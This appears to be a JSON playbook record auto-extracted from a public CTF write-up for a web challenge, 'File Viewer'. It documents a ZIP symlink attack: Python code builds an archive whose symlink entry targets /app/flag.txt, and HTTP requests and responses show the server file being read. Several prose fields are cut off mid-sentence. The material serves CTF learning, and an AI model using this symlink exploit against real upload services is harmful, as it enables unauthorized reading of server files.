@@ -1,0 +1,198 @@
+{
+  "id": "ushoxa-hi-cyber-con-2026-ctf-b1447d3d9593",
+  "technique_id": "TECH-E56188A7B326C806",
+  "name": "File Viewer — Web CTF Writeup",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "file_upload",
+  "platform": "HI Cyber Con 2026 CTF",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Python",
+    ".NET"
+  ],
+  "description": "Upload a file and explore the results. Challenge URL: https://file-viewer-77f6e74246b1.chall.hiddeninvestigations.net The challenge provides a simple web application called Zip Checker. Users can upload ZIP archives, view their contents, and access extracted files through generated URLs. Our objective was to discover a vulnerability that would allow us to retrieve the flag stored on the server.",
+  "concept": "The next step was to determine whether the application safely handled potentially malicious ZIP entries. We investigated several attack vectors: ZIP path traversal (Zip Slip) Command injection through filenames Template injection Symbolic links pointing outside the extraction directory The command-injection tests did not reveal execution, and direct traversal requests returned HTTP 404. However, testing symbolic links produced interesting results. A ZIP file can contain symbolic-link entries rather than ordinary files. A symbolic link references another path on the filesystem. If the server extracts such an entry and follows the symbolic link while serving it, an attacker may be able to read",
+  "objective": "Reproduce the documented solution for File Viewer — Web CTF Writeup and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "2. Reconnaissance",
+    "4. Exploitation",
+    "4. Exploitation (command 2)"
+  ],
+  "flag_method": {
+    "method": "The source documents the flag in the '7. Flag' section.",
+    "location": "7. Flag",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ushoxa/HI-Cyber-Con-2026-CTF",
+    "url": "https://github.com/ushoxa/HI-Cyber-Con-2026-CTF/blob/5a244e972dd80965ae1d786de3661c334351a04e/Web/File%20Viewer/File%20Viewer.md",
+    "author": "ushoxa",
+    "license": "not stated",
+    "path": "Web/File Viewer/File Viewer.md",
+    "commit": "5a244e972dd80965ae1d786de3661c334351a04e",
+    "retrieved_at": "2026-11-26T17:58:22.485366+00:00",
+    "content_sha256": "4f17b51e43606d1819c2670e71bc0cb6c5fdddc237872f512f8273f5b41316d8",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "049cd0e1f83abf21b2e6d737c4bdbb0e76c3465329e797197b75f24339feab62",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/ushoxa/HI-Cyber-Con-2026-CTF/blob/5a244e972dd80965ae1d786de3661c334351a04e/Web/File%20Viewer/File%20Viewer.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ushoxa/HI-Cyber-Con-2026-CTF/blob/5a244e972dd80965ae1d786de3661c334351a04e/Web/File%20Viewer/File%20Viewer.md"
+  ],
+  "source_repository": "ushoxa/HI-Cyber-Con-2026-CTF",
+  "author": "ushoxa",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:58:22.485399+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "File Viewer — Web CTF Writeup",
+      "file_upload",
+      "HI Cyber Con 2026 CTF"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "2-reconnaissance",
+      "phase": "recon",
+      "title": "2. Reconnaissance",
+      "action": "Visiting the website revealed a file-upload form. The application accepts ZIP archives and processes them using the following endpoint: The uploaded file is provided through the file field. After uploading a normal ZIP archive containing hello.txt, the application returned a page listing the extracted file. The generated file URL followed this structure: For example: Opening this URL returned the original file contents. This demonstrated that uploaded archive members were being made accessible t\n\nDocumented artifact:\nPOST /analyze\nContent-Type: multipart/form-data",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "//hello.txt\n...\n/fa17fe78b6e30989aadf38cabfc6673f/hello.txt",
+      "next_step": "4. Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploitation",
+      "phase": "exploitation",
+      "title": "4. Exploitation",
+      "action": "We created a malicious ZIP archive containing symbolic links to several possible flag locations. The most important entry was: The ZIP symlink can be constructed using Python's zipfile module: Here: create_system = 3 identifies the entry as using Unix filesystem metadata. stat.S_IFLNK marks the archive entry as a symbolic link. /app/flag.txt is the target path encoded as the symlink contents. We uploaded this archive through the application's /analyze endpoint. The application successfully proce",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import zipfile\nimport stat\n\nwith zipfile.ZipFile(\"exploit.zip\", \"w\") as z:\n    info = zipfile.ZipInfo(\"links/flag.txt\")\n\n    info.create_system = 3\n\n    info.external_attr = (\n        stat.S_IFLNK | 0o777\n    ) << 16\n\n    z.writestr(info, \"/app/flag.txt\")",
+      "language": "python",
+      "tool": "",
+      "expected": "links/probe_03.txt -> /app/flag.txt\n...\nHTTP 200 OK\nContent-Type: text/plain; charset=utf-8\n\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploitation-command-2",
+      "phase": "exploitation",
+      "title": "4. Exploitation (command 2)",
+      "action": "We created a malicious ZIP archive containing symbolic links to several possible flag locations. The most important entry was: The ZIP symlink can be constructed using Python's zipfile module: Here: create_system = 3 identifies the entry as using Unix filesystem metadata. stat.S_IFLNK marks the archive entry as a symbolic link. /app/flag.txt is the target path encoded as the symlink contents. We uploaded this archive through the application's /analyze endpoint. The application successfully proce\n\nDocumented artifact:\nGET //links/probe_03.txt",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "links/probe_03.txt -> /app/flag.txt\n...\nHTTP 200 OK\nContent-Type: text/plain; charset=utf-8\n\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "2-reconnaissance",
+      "phase": "recon",
+      "title": "2. Reconnaissance",
+      "action": "Visiting the website revealed a file-upload form. The application accepts ZIP archives and processes them using the following endpoint: The uploaded file is provided through the file field. After uploading a normal ZIP archive containing hello.txt, the application returned a page listing the extracted file. The generated file URL followed this structure: For example: Opening this URL returned the original file contents. This demonstrated that uploaded archive members were being made accessible t\n\nDocumented artifact:\nPOST /analyze\nContent-Type: multipart/form-data",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "//hello.txt\n...\n/fa17fe78b6e30989aadf38cabfc6673f/hello.txt",
+      "next_step": "4. Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploitation",
+      "phase": "exploitation",
+      "title": "4. Exploitation",
+      "action": "We created a malicious ZIP archive containing symbolic links to several possible flag locations. The most important entry was: The ZIP symlink can be constructed using Python's zipfile module: Here: create_system = 3 identifies the entry as using Unix filesystem metadata. stat.S_IFLNK marks the archive entry as a symbolic link. /app/flag.txt is the target path encoded as the symlink contents. We uploaded this archive through the application's /analyze endpoint. The application successfully proce",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import zipfile\nimport stat\n\nwith zipfile.ZipFile(\"exploit.zip\", \"w\") as z:\n    info = zipfile.ZipInfo(\"links/flag.txt\")\n\n    info.create_system = 3\n\n    info.external_attr = (\n        stat.S_IFLNK | 0o777\n    ) << 16\n\n    z.writestr(info, \"/app/flag.txt\")",
+      "language": "python",
+      "tool": "",
+      "expected": "links/probe_03.txt -> /app/flag.txt\n...\nHTTP 200 OK\nContent-Type: text/plain; charset=utf-8\n\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploitation-command-2",
+      "phase": "exploitation",
+      "title": "4. Exploitation (command 2)",
+      "action": "We created a malicious ZIP archive containing symbolic links to several possible flag locations. The most important entry was: The ZIP symlink can be constructed using Python's zipfile module: Here: create_system = 3 identifies the entry as using Unix filesystem metadata. stat.S_IFLNK marks the archive entry as a symbolic link. /app/flag.txt is the target path encoded as the symlink contents. We uploaded this archive through the application's /analyze endpoint. The application successfully proce\n\nDocumented artifact:\nGET //links/probe_03.txt",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "links/probe_03.txt -> /app/flag.txt\n...\nHTTP 200 OK\nContent-Type: text/plain; charset=utf-8\n\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:58:23.218336+00:00",
+  "updated_at": "2026-11-26T17:58:23.218353+00:00"
+}
